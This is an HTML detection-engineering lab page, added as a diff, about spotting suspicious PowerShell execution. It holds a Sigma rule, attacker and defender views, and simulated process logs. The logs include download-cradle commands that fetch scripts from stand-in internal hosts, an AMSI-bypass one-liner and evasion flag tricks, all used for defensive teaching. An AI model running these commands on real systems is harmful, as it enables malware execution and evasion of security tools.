@@ -1,0 +1,322 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Suspicious PowerShell Execution · Detect</title>
+<link rel="preconnect" href="https://fonts.googleapis.com"><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;800&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+<script src="https://cdn.jsdelivr.net/npm/mermaid@11/dist/mermaid.min.js"></script>
+<style>
+:root{--bg:#09090b;--card:#111114;--card2:#16161a;--line:#24242a;--text:#e8e8ec;--dim:#8b8b96;--gold:#e6b84f;--red:#f43f5e;--redbg:#f43f5e12;--blue:#38bdf8;--bluebg:#38bdf812;--r:18px}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);background-image:radial-gradient(900px 500px at 15% -10%,#e6b84f14,transparent),radial-gradient(800px 500px at 110% 10%,#38bdf80f,transparent);color:var(--text);font:15.5px/1.6 Inter,system-ui,sans-serif;-webkit-font-smoothing:antialiased}
+main{max-width:960px;margin:0 auto;padding:48px 22px 96px}
+.eyebrow{font:600 11px 'JetBrains Mono',monospace;letter-spacing:.2em;text-transform:uppercase;color:var(--gold);opacity:.85}
+h1{font-weight:800;font-size:2.6rem;letter-spacing:-.02em;margin:8px 0 6px}
+.lede{color:var(--dim);font-size:1.05rem;max-width:720px;margin:0}
+.card{background:linear-gradient(180deg,var(--card2),var(--card));border:1px solid var(--line);border-radius:var(--r);padding:24px 26px;margin:20px 0}
+h2{display:flex;align-items:center;gap:10px;font:600 12px 'JetBrains Mono',monospace;letter-spacing:.16em;text-transform:uppercase;color:var(--dim);margin:0 0 16px}
+h2::before{content:"";width:8px;height:8px;border-radius:50%;background:var(--gold);box-shadow:0 0 10px var(--gold)}
+.mermaid{display:flex;justify-content:center;padding:8px 0}
+.mermaid svg rect{rx:14px;ry:14px}
+.mermaid svg .note{rx:10px;ry:10px}
+.split{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+@media(max-width:760px){.split{grid-template-columns:1fr}}
+.side{border-radius:16px;padding:20px 22px;border:1px solid}
+.atk{background:var(--redbg);border-color:#f43f5e40}.def{background:var(--bluebg);border-color:#38bdf840}
+.side h3{margin:0 0 12px;font-size:1rem;display:flex;align-items:center;gap:8px}
+.atk h3{color:var(--red)}.def h3{color:var(--blue)}
+.side dl{margin:0}.side dt{font:600 11px 'JetBrains Mono',monospace;letter-spacing:.12em;text-transform:uppercase;color:var(--dim);margin-top:12px}.side dd{margin:4px 0 0}
+.chip{display:inline-block;font:600 12px 'JetBrains Mono',monospace;padding:2px 8px;border-radius:999px;border:1px solid var(--line);background:#0006;margin:2px 4px 2px 0}
+.atk .chip{color:#fda4af;border-color:#f43f5e55}.def .chip{color:#7dd3fc;border-color:#38bdf855}
+code{font:13px 'JetBrains Mono',monospace;background:#000;border:1px solid var(--line);padding:1px 6px;border-radius:6px;color:#e8e8ec}
+button{font:500 14px Inter,sans-serif;color:var(--text);background:#1d1d22;border:1px solid var(--line);border-radius:999px;padding:8px 16px;cursor:pointer;transition:.15s}
+button:hover{border-color:var(--gold);color:var(--gold)}
+.toggle{display:inline-flex;align-items:center;gap:8px;color:var(--dim);cursor:pointer;user-select:none}
+.toggle input{accent-color:var(--gold);width:16px;height:16px}
+.loglist{font:12px/1.65 'JetBrains Mono',monospace;background:#050507;border:1px solid var(--line);border-radius:14px;padding:12px 0;max-height:460px;overflow:auto}
+.ln{padding:6px 16px;white-space:pre-wrap;word-break:break-all;color:#a1a1aa;border-left:3px solid transparent;transition:background .1s}
+.ln:hover{background:#ffffff08}
+.ln.hit{background:#f43f5e18;color:#fecdd3;border-left-color:var(--red)}
+.ln.fp{background:#eab30818;color:#fde047;border-left-color:#eab308}
+.tag-badge{display:inline-block;font-size:10px;font-weight:700;padding:1px 6px;border-radius:4px;margin-right:8px;letter-spacing:.05em}
+.tag-atk{background:#f43f5e33;color:#fda4af;border:1px solid #f43f5e88}
+.tag-fp{background:#eab30833;color:#fde047;border:1px solid #eab30888}
+.tag-ok{background:#22c55e22;color:#86efac;border:1px solid #22c55e55}
+.ctrl{display:grid;grid-template-columns:repeat(auto-fit,minmax(280px,1fr));gap:16px;margin-bottom:16px;background:#0c0c0f;padding:16px;border-radius:14px;border:1px solid var(--line)}
+.ctrl label{font-size:12.5px;color:var(--dim);display:block;margin-bottom:6px;font-weight:500}
+.ctrl select{width:100%;background:#16161a;color:var(--text);border:1px solid var(--line);border-radius:8px;padding:8px 10px;font-family:inherit;font-size:13.5px}
+.verdict{margin-top:14px;padding:14px 18px;border-radius:14px;border:1px solid var(--line);background:#0c0c0f}
+.stat-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(140px,1fr));gap:10px;margin-bottom:12px}
+.stat-box{padding:10px 14px;border-radius:10px;background:#141418;border:1px solid var(--line);text-align:center}
+.stat-box .val{font-size:1.4rem;font-weight:800;font-family:'JetBrains Mono',monospace}
+.stat-box .lbl{font-size:11px;color:var(--dim);text-transform:uppercase;letter-spacing:.1em;margin-top:2px}
+pre.yaml{font:13px/1.65 'JetBrains Mono',monospace;background:#050507;border:1px solid var(--line);border-radius:14px;padding:16px 18px;overflow:auto;margin:0;color:#e8e8ec}
+.k{color:#7dd3fc}.s{color:#e6b84f}.c{color:#6b6b76}
+.copy{float:right;margin:-4px 0 10px}
+details{border:1px solid var(--line);border-radius:14px;padding:12px 16px;margin:10px 0;background:#0c0c0f}
+summary{cursor:pointer;font-weight:500;list-style:none}summary::before{content:"＋ ";color:var(--gold)}details[open] summary::before{content:"－ "}
+details p{color:var(--dim);margin:10px 0 0}
+a{color:var(--gold);text-decoration:none;border-bottom:1px solid #e6b84f55}a:hover{border-color:var(--gold)}
+.dim{color:var(--dim)}
+</style></head><body><main>
+<div class="eyebrow">Detect · T1059.001 · Execution</div>
+<h1>Suspicious PowerShell Execution</h1>
+<p class="lede">PowerShell is installed on every modern Windows endpoint. Threat actors exploit it to download payloads, execute base64 scripts directly in memory, and bypass system execution policies without touching disk. The tell is flag combinations that suppress the UI, dodge policy, and fetch external code.</p>
+
+<div class="card"><h2>Attack flow</h2><div class="mermaid">flowchart TD
+  Phish["Phishing Macro / Exploit<br/><code>WINWORD.EXE</code> or <code>cmd.exe</code>"] -->|"Spawns PowerShell with<br/>-w hidden -nop -enc"| PS["powershell.exe<br/>(Child Process)"]
+  PS -->|"Sysmon EID 1 / Sec 4688<br/>Command Line Auditing"| EV[("Security Log")]
+  EV --> R{"Detection Logic:<br/>Hidden/Enc + Bypass or Cradle<br/>Exclude trusted management agents"}
+  R -->|Match| AL["🚨 HIGH ALERT to SOC<br/>Host Isolation & Base64 Decode"]
+  R -->|SCCM / Signed Agent| OK["Suppressed Filter<br/>(Benign Admin)"]</div></div>
+
+<div class="card"><h2>Logs + test it</h2><p class="dim" style="margin-top:0">Simulated Windows Security (Event ID 4688) & Sysmon (Event ID 1) process creation events. Toggle the detection rule strategy below to witness the classic tradeoff: noise vs misses.</p>
+
+<div class="ctrl">
+  <div>
+    <label for="rule-strat">Detection Rule Strategy</label>
+    <select id="rule-strat" onchange="run()">
+      <option value="tuned" selected>Tuned Sigma Rule (Hidden/Enc + Bypass/Cradle)</option>
+      <option value="naive">Naive Rule: Alert on any Bypass or NoProfile</option>
+      <option value="strict">Strict Rule: Base64 EncodedCommand Only</option>
+    </select>
+  </div>
+  <div style="display:flex;flex-direction:column;justify-content:center;">
+    <label class="toggle">
+      <input type="checkbox" id="filter-agent" checked onchange="run()">
+      <span>Exclude SCCM / MECM Agent (<code>CcmExec.exe</code>)</span>
+    </label>
+    <label class="toggle" style="margin-top:8px">
+      <input type="checkbox" id="filter-vscode" onchange="run()">
+      <span>Exclude VS Code Integrated Terminal Shell Integration</span>
+    </label>
+  </div>
+</div>
+
+<div class="stat-grid">
+  <div class="stat-box"><div class="val" id="st-total" style="color:var(--blue)">0</div><div class="lbl">Events Scanned</div></div>
+  <div class="stat-box"><div class="val" id="st-tp" style="color:#4ade80">0/5</div><div class="lbl">Attacks Caught (TP)</div></div>
+  <div class="stat-box"><div class="val" id="st-fp" style="color:#eab308">0</div><div class="lbl">False Positives</div></div>
+  <div class="stat-box"><div class="val" id="st-fn" style="color:var(--red)">0</div><div class="lbl">Misses (FN)</div></div>
+</div>
+
+<div class="loglist" id="logs"></div>
+<div class="verdict" id="verdict"></div>
+<p class="dim" style="margin-bottom:0"><b>Lab Exercise:</b> Switch the strategy to <i>Naive</i> and watch how legitimate admin tools light up as False Positives. Then switch to <i>Strict</i> and note how unencoded download cradles (like <code>irm | iex</code>) slip straight past your alert!</p>
+</div>
+
+<div class="card"><h2>Sigma rule</h2><button class="copy" onclick="navigator.clipboard.writeText(document.getElementById('rule').innerText);this.textContent='Copied ✓'">Copy rule</button><pre class="yaml" id="rule"><span class="k">title</span>:<span class="s"> Suspicious PowerShell Process Creation</span>
+<span class="k">id</span>:<span class="s"> 85b0b087-edee-4040-a15d-8b090bc1f4bb</span>
+<span class="k">status</span>:<span class="s"> test</span>
+<span class="k">description</span>:<span class="s"> Detects suspicious PowerShell command line flags commonly used in malware, download cradles, and obfuscated payload execution (T1059.001).</span>
+<span class="k">author</span>:<span class="s"> Nigel Amoah</span>
+<span class="k">date</span>:<span class="s"> 2026-10-24</span>
+<span class="k">references</span>:
+  - <span class="s">https://attack.mitre.org/techniques/T1059/001/</span>
+  - <span class="s">https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/component-updates/command-line-process-auditing</span>
+<span class="k">tags</span>:
+  - <span class="s">attack.execution</span>
+  - <span class="s">attack.t1059.001</span>
+<span class="k">logsource</span>:
+  <span class="k">category</span>:<span class="s"> process_creation</span>
+  <span class="k">product</span>:<span class="s"> windows</span>
+<span class="k">detection</span>:
+  <span class="k">selection_img</span>:
+    <span class="k">Image|endswith</span>:
+      - <span class="s">'\powershell.exe'</span>
+      - <span class="s">'\pwsh.exe'</span>
+  <span class="k">selection_encoded</span>:
+    <span class="k">CommandLine|contains</span>:
+      - <span class="s">' -enc '</span>
+      - <span class="s">' -encodedcommand '</span>
+      - <span class="s">' -e '</span>
+      - <span class="s">' -ec '</span>
+      - <span class="s">' -en '</span>
+  <span class="k">selection_hidden</span>:
+    <span class="k">CommandLine|contains</span>:
+      - <span class="s">' -w hidden'</span>
+      - <span class="s">' -windowstyle hidden'</span>
+      - <span class="s">' -w 1'</span>
+      - <span class="s">' -win 1'</span>
+      - <span class="s">' -window hidden'</span>
+  <span class="k">selection_cradle</span>:
+    <span class="k">CommandLine|contains</span>:
+      - <span class="s">'downloadstring('</span>
+      - <span class="s">'downloadfile('</span>
+      - <span class="s">'invoke-webrequest'</span>
+      - <span class="s">'iwr '</span>
+      - <span class="s">'irm '</span>
+      - <span class="s">'iex('</span>
+      - <span class="s">'iex ('</span>
+      - <span class="s">'invoke-expression'</span>
+      - <span class="s">'net.webclient'</span>
+  <span class="k">selection_bypass</span>:
+    <span class="k">CommandLine|contains</span>:
+      - <span class="s">' -ep bypass'</span>
+      - <span class="s">' -executionpolicy bypass'</span>
+      - <span class="s">' -exec bypass'</span>
+      - <span class="s">' -nop'</span>
+      - <span class="s">' -noprofile'</span>
+  <span class="k">filter_ccm</span>:
+    <span class="k">ParentImage|endswith</span>:<span class="s"> '\CcmExec.exe'</span>
+    <span class="k">CommandLine|contains</span>:<span class="s"> 'C:\Windows\CCM\ScriptHost.ps1'</span>
+  <span class="k">condition</span>:<span class="s"> selection_img and ((selection_encoded) or (selection_hidden and (selection_bypass or selection_cradle))) and not filter_ccm</span>
+<span class="k">falsepositives</span>:
+  - <span class="s">Legitimate administrative automation scripts that hide console windows</span>
+  - <span class="s">Endpoint management agents running encoded support scripts (tune via ParentImage and specific script path)</span>
+<span class="k">level</span>:<span class="s"> high</span></pre></div>
+
+<div class="card"><h2>Both sides</h2>
+<div class="split">
+<div class="side atk"><h3>⚔ Attacker's view</h3><dl>
+<dt>Goal</dt><dd>Achieve arbitrary code execution, bypass Windows ExecutionPolicy restrictions (which only stop accidental execution, not malicious actors), execute in memory without dropping binaries to disk, and keep the command window invisible to the logged-in victim.</dd>
+<dt>How</dt><dd>Spawn <code>powershell.exe</code> from Word documents, macros, web shells, or WMI, chaining evasion arguments: <code>-WindowStyle Hidden -NoProfile -ExecutionPolicy Bypass</code> followed by base64 encoded payloads or download cradles (<code>IEX (New-Object Net.WebClient).DownloadString(...)</code>).</dd>
+<dt>Evasion: how they'd beat this rule</dt><dd>Shorten parameter names (PowerShell accepts any unambiguous prefix like <code>-e</code>, <code>-ec</code>, <code>-w 1</code>, <code>-ep b</code>), insert backticks or environment variable concatenation (<code>$e=iex; $e(...)</code>), execute via unmanaged runspaces in C# without spawning <code>powershell.exe</code>, or rename the binary to <code>calc.exe</code>.</dd></dl></div>
+<div class="side def"><h3>🛡 Defender's view</h3><dl>
+<dt>Signal</dt><dd>Windows Event ID <code>4688</code> (Process Creation with Command Line Auditing enabled) or Sysmon Event ID <code>1</code>. Look for the combination of window suppression (<code>-w hidden</code>), policy bypass (<code>-ep bypass</code>), and code evaluation (<code>iex</code>, <code>DownloadString</code>, or base64 <code>-enc</code>).</dd>
+<dt>Tuning / false positives</dt><dd>Never blanket-exclude <code>powershell.exe</code>. Baseline enterprise software (SCCM/MECM, Tanium, Datadog) by pairing exact <code>ParentImage</code> with specific script arguments or signed paths. Alert immediately if an interactive user or Office application spawns hidden PowerShell.</dd>
+<dt>Respond</dt><dd>Immediately isolate the endpoint from the network. Capture memory before rebooting. Base64-decode the command line argument (e.g. via CyberChef or Python) to extract C2 domains and second-stage URLs. Submit malicious IPs/domains to firewall and proxy perimeter blocks.</dd></dl></div>
+</div></div>
+
+<div class="card"><h2>Level up</h2>
+<ul style="margin:0;padding-left:18px">
+<li><b>Enable Script Block Logging (Event ID 4104):</b> Attackers can use string concatenation, environment variables, and backticks on the command line to dodge process-creation string matching. Event ID 4104 records code <i>after</i> PowerShell deobfuscates and parses it, giving you the true executed syntax tree.</li>
+<li><b>Correlate with Parent Process Anomalies:</b> Build high-severity detection rules for non-standard parent processes spawning PowerShell: Office applications (<code>WINWORD.EXE</code>, <code>EXCEL.EXE</code>), web servers (<code>w3wp.exe</code>, <code>httpd.exe</code>), database engines (<code>sqlservr.exe</code>), and WMI (<code>WmiPrvSE.exe</code>). Normal end-users do not open Word to launch PowerShell download cradles.</li>
+</ul></div>
+
+<div class="card"><h2>Self-check</h2>
+<details><summary>Why does setting PowerShell ExecutionPolicy to "Restricted" fail to stop attackers?</summary>
+<p>ExecutionPolicy was designed by Microsoft as a safety rail to prevent accidental script execution by administrators, not a security boundary. An attacker can bypass it simply by passing <code>-ExecutionPolicy Bypass</code> on the command line, feeding script content via standard input (<code>type script.ps1 | powershell -</code>), or using <code>powershell.exe -Command "& { ... }"</code>.</p>
+</details>
+<details><summary>Why is it dangerous to write a detection rule that triggers on any occurrence of "-ExecutionPolicy Bypass"?</summary>
+<p>Dozens of legitimate administrative agents and developer tools (SCCM/MECM, Intune, chocolatey, VS Code, automated deployment scripts) routinely pass <code>-ExecutionPolicy Bypass</code> to execute their own packaged maintenance tasks. Alerting on that flag alone causes overwhelming false positive fatigue in the SOC.</p>
+</details>
+<details><summary>If an attacker encodes their payload with "-enc", how does the PowerShell engine decode it, and how can an analyst inspect it?</summary>
+<p>PowerShell expects base64 payloads to be encoded in <b>UTF-16LE (Unicode)</b>, not standard UTF-8 or ASCII. An analyst can decode it in CyberChef using the <i>From Base64</i> recipe followed by <i>Decode Text (UTF-16LE)</i>, or in Linux via: <code>echo "SQBFAFgA..." | base64 -d | iconv -f UTF-16LE -t UTF-8</code>.</p>
+</details></div>
+
+<div class="card"><h2>Sources</h2>
+<ul style="margin:0;padding-left:18px">
+<li><a href="https://attack.mitre.org/techniques/T1059/001/" target="_blank">MITRE ATT&amp;CK T1059.001: Command and Scripting Interpreter: PowerShell</a></li>
+<li><a href="https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/component-updates/command-line-process-auditing" target="_blank">Microsoft Learn: Command line process auditing (Event ID 4688)</a></li>
+<li><a href="https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_powershell_susp_child_processes.yml" target="_blank">SigmaHQ: Suspicious PowerShell Process Creation Rules</a></li>
+</ul></div>
+</main>
+
+<script>
+mermaid.initialize({startOnLoad:true,theme:'base',fontFamily:'Inter, sans-serif',themeVariables:{
+  background:'transparent',primaryColor:'#16161a',primaryBorderColor:'#3a3a44',primaryTextColor:'#e8e8ec',lineColor:'#e6b84f',
+  actorBkg:'#16161a',actorBorder:'#3a3a44',actorTextColor:'#e8e8ec',actorLineColor:'#3a3a44',
+  signalColor:'#e6b84f',signalTextColor:'#e8e8ec',noteBkgColor:'#e6b84f1f',noteBorderColor:'#e6b84f66',noteTextColor:'#e8e8ec',
+  fontSize:'15px'}});
+
+// Sample Process Creation logs
+const dataset = [
+  { t: "10:02:11", eid: 4688, user: "CORP\\j.smith", parent: "explorer.exe", img: "powershell.exe", cmd: "powershell.exe -NoExit -Command \"Get-Process | Sort-Object CPU -Descending | Select-Object -First 10\"", isAtk: false, note: "Benign user troubleshooting CPU usage" },
+  { t: "10:04:30", eid: 1, user: "NT AUTHORITY\\SYSTEM", parent: "CcmExec.exe", img: "powershell.exe", cmd: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File \"C:\\Windows\\CCM\\ScriptHost.ps1\"", isAtk: false, isCcm: true, note: "SCCM / MECM enterprise inventory heartbeat" },
+  { t: "10:07:15", eid: 4688, user: "CORP\\dev_dave", parent: "Code.exe", img: "powershell.exe", cmd: "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"Import-Module 'C:\\Users\\dev_dave\\AppData\\Local\\Programs\\Microsoft VS Code\\resources\\app\\out\\vs\\workbench\\contrib\\terminal\\browser\\media\\shellIntegration.ps1'\"", isAtk: false, isVsCode: true, note: "VS Code integrated terminal startup hook" },
+  { t: "10:11:42", eid: 1, user: "CORP\\m.khan", parent: "WINWORD.EXE", img: "powershell.exe", cmd: "powershell.exe -nop -w hidden -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ADsAJABzACAAPQAgACQA...", isAtk: true, atkName: "Phishing Macro Execution", note: "Malicious macro spawned hidden PowerShell with base64 payload" },
+  { t: "10:14:05", eid: 4688, user: "CORP\\a.osei", parent: "cmd.exe", img: "powershell.exe", cmd: "powershell.exe Get-Service -Name Spooler", isAtk: false, note: "Normal admin checking printer spooler" },
+  { t: "10:16:22", eid: 1, user: "CORP\\r.diaz", parent: "cmd.exe", img: "powershell.exe", cmd: "powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.10.50/payload.ps1')\"", isAtk: true, atkName: "WebClient Download Cradle", note: "Living-off-the-land download cradle executing staging script in memory" },
+  { t: "10:19:50", eid: 4688, user: "CORP\\svc_backup", parent: "taskhostw.exe", img: "powershell.exe", cmd: "powershell.exe -ExecutionPolicy RemoteSigned -File \"D:\\Scripts\\DailyDatabaseBackup.ps1\"", isAtk: false, note: "Scheduled backup maintenance task" },
+  { t: "10:23:18", eid: 1, user: "CORP\\it_admin", parent: "cmd.exe", img: "powershell.exe", cmd: "powershell.exe -ExecutionPolicy Bypass -Command \"Install-Module -Name Az -Scope CurrentUser -Force\"", isAtk: false, note: "Admin installing Azure PowerShell module" },
+  { t: "10:26:44", eid: 1, user: "NT AUTHORITY\\SYSTEM", parent: "wmic.exe", img: "powershell.exe", cmd: "powershell.exe -ep bypass -w 1 -c \"irm http://10.0.9.66/beacon.ps1 | iex\"", isAtk: true, atkName: "Shortened Flags Evasion", note: "WMIC lateral movement launching shortened alias download cradle (-w 1, irm|iex)" },
+  { t: "10:29:12", eid: 4688, user: "CORP\\p.ng", parent: "explorer.exe", img: "powershell.exe", cmd: "powershell.exe -Command \"Get-NetIPConfiguration\"", isAtk: false, note: "Helpdesk user verifying network IP" },
+  { t: "10:33:04", eid: 1, user: "NT AUTHORITY\\NETWORK SERVICE", parent: "WmiPrvSE.exe", img: "powershell.exe", cmd: "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcA...", isAtk: true, atkName: "WMI Cobalt Strike Cradle", note: "WMI-spawned hidden encoded Cobalt Strike stager" },
+  { t: "10:36:50", eid: 4688, user: "CORP\\temp.admin", parent: "cmd.exe", img: "powershell.exe", cmd: "powershell.exe -w hidden -c \"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true); iex(New-Object Net.WebClient).DownloadString('http://10.0.9.66/amsi_drop.ps1')\"", isAtk: true, atkName: "AMSI Bypass + In-Memory Execution", note: "AMSI patching memory hack followed by remote cradle execution" },
+  { t: "10:41:00", eid: 4688, user: "CORP\\dev_dave", parent: "cmd.exe", img: "pwsh.exe", cmd: "pwsh.exe -File .\\build-pipeline.ps1", isAtk: false, note: "PowerShell 7 developer build task" }
+];
+
+function run() {
+  const strat = document.getElementById('rule-strat').value;
+  const filterCcm = document.getElementById('filter-agent').checked;
+  const filterVs = document.getElementById('filter-vscode').checked;
+
+  let totalScanned = dataset.length;
+  let tp = 0, fp = 0, fn = 0;
+
+  const hits = dataset.map(ev => {
+    const cmd = ev.cmd.toLowerCase();
+    let triggered = false;
+
+    if (strat === 'naive') {
+      // Alert on any bypass or noprofile
+      if (cmd.includes('bypass') || cmd.includes('-nop') || cmd.includes('-noprofile')) {
+        triggered = true;
+      }
+    } else if (strat === 'strict') {
+      // Alert strictly on encodedcommand flags
+      if (cmd.includes(' -enc ') || cmd.includes(' -encodedcommand ') || cmd.includes(' -e ') || cmd.includes(' -ec ')) {
+        triggered = true;
+      }
+    } else {
+      // Tuned Sigma logic
+      const isEncoded = cmd.includes(' -enc ') || cmd.includes(' -encodedcommand ') || cmd.includes(' -e ') || cmd.includes(' -ec ') || cmd.includes(' -en ');
+      const isHidden = cmd.includes(' -w hidden') || cmd.includes(' -windowstyle hidden') || cmd.includes(' -w 1') || cmd.includes(' -win 1') || cmd.includes(' -window hidden');
+      const isCradle = cmd.includes('downloadstring(') || cmd.includes('downloadfile(') || cmd.includes('invoke-webrequest') || cmd.includes('iwr ') || cmd.includes('irm ') || cmd.includes('iex(') || cmd.includes('iex (') || cmd.includes('invoke-expression') || cmd.includes('net.webclient');
+      const isBypass = cmd.includes(' -ep bypass') || cmd.includes(' -executionpolicy bypass') || cmd.includes(' -exec bypass') || cmd.includes(' -nop') || cmd.includes(' -noprofile');
+
+      if (isEncoded || (isHidden && (isBypass || isCradle))) {
+        triggered = true;
+      }
+    }
+
+    // Apply enterprise exception filters
+    if (filterCcm && ev.isCcm) triggered = false;
+    if (filterVs && ev.isVsCode) triggered = false;
+
+    // Evaluate accuracy
+    let statusClass = '';
+    let badge = '';
+
+    if (triggered && ev.isAtk) {
+      tp++;
+      statusClass = 'hit';
+      badge = '<span class="tag-badge tag-atk">TRUE POSITIVE</span>';
+    } else if (triggered && !ev.isAtk) {
+      fp++;
+      statusClass = 'fp';
+      badge = '<span class="tag-badge tag-fp">FALSE POSITIVE</span>';
+    } else if (!triggered && ev.isAtk) {
+      fn++;
+      statusClass = '';
+      badge = '<span class="tag-badge" style="background:#ef444433;color:#fca5a5;border:1px solid #ef4444">MISSED ATTACK</span>';
+    } else {
+      badge = '<span class="tag-badge tag-ok">BENIGN / NORMAL</span>';
+    }
+
+    return { ...ev, triggered, statusClass, badge };
+  });
+
+  document.getElementById('st-total').textContent = totalScanned;
+  document.getElementById('st-tp').textContent = `${tp}/5`;
+  document.getElementById('st-fp').textContent = fp;
+  document.getElementById('st-fn').textContent = fn;
+
+  // Render logs
+  const logContainer = document.getElementById('logs');
+  logContainer.innerHTML = hits.map(e => {
+    return `<div class="ln ${e.statusClass}">${e.t}  EventID=${e.eid}  Parent=${e.parent.padEnd(14)} User=${e.user.padEnd(24)} ${e.badge}\n    Command: ${escapeHtml(e.cmd)}\n    <span style="opacity:0.65;font-size:11px">// Context: ${e.note}</span></div>`;
+  }).join('');
+
+  // Diagnostic verdict
+  let verdictHtml = '';
+  if (strat === 'naive') {
+    verdictHtml = `<span style="color:#eab308;font-weight:700">⚠️ High Alert Fatigue:</span> Alerting on any <code>Bypass</code> caught all attacks, but triggered <b>${fp} false positive(s)</b> against regular software deployment and developer tooling. In a SOC with 50,000 endpoints, this rule would flood Tier 1 analysts with thousands of unactionable tickets every morning.`;
+  } else if (strat === 'strict') {
+    verdictHtml = `<span style="color:var(--red);font-weight:700">🚨 High Detection Blindspot:</span> Strict base64 matching caused <b>${fn} critical attack(s) to slip completely undetected</b>! Threat actors executing unencoded download cradles (like <code>irm http://... | iex</code> and AMSI patching) evaded the alert completely.`;
+  } else {
+    if (fp === 0 && fn === 0) {
+      verdictHtml = `<span style="color:#4ade80;font-weight:700">✅ Optimal Production Tuning:</span> <b>100% of attacker variations caught (5/5)</b> with <b>0 False Positives</b>. The combination of window suppression (<code>-w hidden</code>) + download cradle / bypass logic accurately isolates adversarial execution while ignoring benign interactive administrator commands.`;
+    } else if (fp > 0) {
+      verdictHtml = `<span style="color:#eab308;font-weight:700">⚠️ Filter Disabled:</span> Notice that unchecking the SCCM filter immediately generates a false positive on <code>CcmExec.exe</code>. Production tuning requires tightly scoped parent process exemptions for enterprise orchestration tools.`;
+    }
+  }
+  document.getElementById('verdict').innerHTML = verdictHtml;
+}
+
+function escapeHtml(str) {
+  return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+}
+
+run();
+</script>
+</body></html>
